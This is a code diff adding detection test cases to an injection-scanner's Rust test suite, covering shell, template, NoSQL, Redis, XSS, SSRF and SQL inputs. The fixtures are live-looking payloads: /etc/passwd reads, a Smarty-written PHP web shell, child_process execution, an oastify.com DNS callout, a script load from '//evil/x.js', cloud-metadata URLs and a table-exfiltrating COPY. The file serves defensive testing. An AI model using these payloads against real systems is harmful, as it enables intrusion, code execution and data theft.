@@ -548,6 +548,7 @@ fn all_analysers_safe_on_2mib_stack_and_bounded_linear() {
         b"<img onerror=".repeat(5_000),
         b"a; ".repeat(15_000),
         b"$(".repeat(20_000),
+        b"@{".repeat(20_000),
         b"{{".repeat(25_000),
         b"{\"$ne\":".repeat(10_000),
         b"http://".repeat(5_000),
@@ -785,6 +786,13 @@ fn compiler_frontend_parser_regressions() {
             (";/???/??t /etc/passwd", Tier::High, "shell.command_chain"),
             (";w^h^o^a^m^i", Tier::High, "shell.command_chain"),
             (";c$@at /etc/passwd", Tier::High, "shell.command_chain"),
+            ("> /tmp/owned", Tier::High, "shell.redirection"),
+            ("< /etc/hosts", Tier::High, "shell.redirection"),
+            (
+                ";$(tr '[a-z]' '[n-za-m]' <<< 'vq')",
+                Tier::High,
+                "shell.command_substitution",
+            ),
         ],
     );
     assert_benign(
@@ -812,9 +820,38 @@ fn compiler_frontend_parser_regressions() {
                 "template.gadget_chain",
             ),
             ("[[271*762]]", Tier::Medium, "template.probe"),
+            ("{{= 7*7}}", Tier::Medium, "template.probe"),
+            (r#"{{"id" | system}}"#, Tier::High, "template.gadget_chain"),
+            (
+                r#"@{var p = new System.Diagnostics.Process();p.StartInfo.FileName="cmd.exe";p.Start();}"#,
+                Tier::High,
+                "template.gadget_chain",
+            ),
+            (
+                "{php system('nslookup oastify.com')}",
+                Tier::High,
+                "template.gadget_chain",
+            ),
+            (
+                r#"{Smarty_Internal_Write_File::writeFile($SCRIPT_NAME,"<?php passthru($_GET['c']); ?>",self::clearConfig())}"#,
+                Tier::High,
+                "template.gadget_chain",
+            ),
+            (
+                "- var require = global.process.mainModule.require\n= require('child_process').execSync('id')",
+                Tier::High,
+                "template.gadget_chain",
+            ),
         ],
     );
-    assert_benign(Language::Template, &["[[WikiPageTitle]]", "{{user.name}}"]);
+    assert_benign(
+        Language::Template,
+        &[
+            "[[WikiPageTitle]]",
+            "{{user.name}}",
+            r#"{"php": "8.3", "mode": "strict"}"#,
+        ],
+    );
 
     // 4. NoSQL structural JSON/JS/RESP parsers (`nosql/`): `\u0024` escaped keys, MongoDB JS
     //    breakouts & `db.<method>()`, Redis RESP array frames, and JSON.NET/GraphQL rejections.
@@ -852,14 +889,115 @@ fn compiler_frontend_parser_regressions() {
                 Tier::High,
                 "nosql.redis_command",
             ),
+            (
+                r#"{"$set": {"isAdmin": true}}"#,
+                Tier::High,
+                "nosql.operator_injection",
+            ),
+            (
+                r#"{"query": {"$currentDate": {"lastModified": true}}}"#,
+                Tier::High,
+                "nosql.operator_injection",
+            ),
+            (
+                r#"SCRIPT LOAD "redis.call('SET','pwned','true')""#,
+                Tier::High,
+                "nosql.redis_command",
+            ),
+            ("DEBUG SEGFAULT", Tier::High, "nosql.redis_command"),
+            (
+                r#"SET __session:admin '{"admin":true}'"#,
+                Tier::High,
+                "nosql.redis_command",
+            ),
         ],
     );
     assert_benign(
         Language::NoSql,
         &[
             r#"{"$type": "ImageItem", "note": "$ne"}"#,
+            r#"{"$set": "not-an-object"}"#,
+            r#"[{"device_id":"abc","event_type":"$identify","user_properties":{"$set":{"plan":"pro"}}}]"#,
+            r#"{"api_key":"k","events":[{"user_properties":{"$set":{"theme":"dark"}}}]}"#,
+            "SET the default value to true",
             "query ($type: CatalogType!, $limit: Int!) { items(type: $type) { id } }",
         ],
+    );
+
+    // 4b. XSS additional grammar specs (AngularJS sinks, standalone eval/DOM script, NUL smuggled, CDATA/comment mXSS).
+    assert_detects(
+        Language::Xss,
+        &[
+            (
+                r#"<div ng-app ng-csp><textarea ng-focus="d=$event.view.document;d.location='//evil/'"></textarea></div>"#,
+                Tier::High,
+                "xss.event_handler",
+            ),
+            ("eval('ale'+'rt(0)')", Tier::High, "xss.js_breakout"),
+            (
+                "script=document.createElement('script');script.src='//evil/x.js';document.head.appendChild(script);",
+                Tier::High,
+                "xss.js_breakout",
+            ),
+            ("/\0alert(1)", Tier::High, "xss.js_breakout"),
+            (
+                "<svg alert(document.domain)>",
+                Tier::High,
+                "xss.event_handler",
+            ),
+            (
+                r#"<IMG SRC="javas<!-- -->cript:alert('XSS')">"#,
+                Tier::High,
+                "xss.javascript_uri",
+            ),
+            (
+                r#"<![CDATA[<]]>SCRIPT<![CDATA[>]]>alert('XSS');<![CDATA[<]]>/SCRIPT<![CDATA[>]]>"#,
+                Tier::High,
+                "xss.script_tag",
+            ),
+        ],
+    );
+    assert_benign(
+        Language::Xss,
+        &[
+            r#"<button ng-click="submitForm()">Save</button>"#,
+            "evaluation of results",
+            "function(){return o(t,r,arguments)||(i=e.apply(null,arguments)),r=arguments,i}",
+            "Qualtrics.SurveyEngine.addOnload(function() { /* Load the QM tag */ var qtm = document.createElement('script'); qtm.type = 'text/javascript'; });",
+        ],
+    );
+
+    // 4c. SSRF additional specs (OCI 192.0.0.192, rancher-metadata, jar: nested, slashless http:127.0.0.1/).
+    assert_detects(
+        Language::Ssrf,
+        &[
+            (
+                "http://192.0.0.192/latest/meta-data/",
+                Tier::High,
+                "ssrf.cloud_metadata",
+            ),
+            (
+                "http://rancher-metadata/latest/",
+                Tier::High,
+                "ssrf.cloud_metadata",
+            ),
+            (
+                "jar:http://127.0.0.1!/",
+                Tier::High,
+                "ssrf.dangerous_scheme",
+            ),
+            ("http:127.0.0.1/", Tier::High, "ssrf.loopback"),
+        ],
+    );
+
+    // 4d. SQL PostgreSQL COPY stacked statement.
+    assert_detects(
+        Language::Sql,
+        &[(
+            "'; COPY users TO '/tmp/users.txt'--",
+            Tier::High,
+            "sql.stacked_statement",
+        )],
     );
 
     // 5. XML/DTD tokenizer & entity-expansion graph (`xml/`): CDATA-wrapped XXE, XSLT,
